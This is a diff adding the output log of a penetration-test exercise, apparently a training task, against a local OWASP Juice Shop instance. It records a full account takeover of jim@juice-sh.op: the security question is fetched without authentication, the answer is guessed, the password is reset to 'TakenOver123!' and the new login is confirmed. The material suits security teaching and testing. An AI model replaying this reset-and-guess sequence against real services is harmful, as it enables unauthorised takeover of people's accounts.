@@ -1,0 +1,29 @@
+==============================================================================
+TAREFA 4 - PTES Password/Authentication Attacks - Reset Jim (takeover)
+Alvo: jim@juice-sh.op
+==============================================================================
+[1] Descobrindo rota de recuperacao de senha...
+    POST http://localhost:3000/rest/user/reset-password -> HTTP 500 (rota confirmada)
+
+[2] Obtendo pergunta de seguranca (sem autenticacao)...
+    GET http://localhost:3000/rest/user/security-question?email=jim@juice-sh.op -> HTTP 200
+    Pergunta: "Your eldest siblings middle name?"
+
+[3] Tentando respostas plausiveis + redefinicao de senha...
+  [!] tentativa  1: answer='Samuel'     -> HTTP 200  '{"user":{"id":2,"username":"","email":"j'
+
+    >>> RESPOSTA ACEITA: 'Samuel'. Senha redefinida para 'TakenOver123!'.
+
+[4] Confirmando tomada de conta: login com a nova senha...
+    POST http://localhost:3000/rest/user/login (nova senha) -> HTTP 200 | login BEM-SUCEDIDO
+
+==============================================================================
+RELATORIO (PTES)
+==============================================================================
+  CONTA COMPROMETIDA: SIM
+    - Pergunta obtida sem autenticacao.
+    - Resposta adivinhada em dicionario curto: 'Samuel'.
+    - Senha redefinida e login confirmado com 'TakenOver123!'.
+  Veredito experimental: VERDADEIRO POSITIVO (account takeover).
+
+  [cleanup] Senha de jim@juice-sh.op deixada como 'TakenOver123!' (instancia de teste descartavel; reset total ocorre ao reiniciar o container).
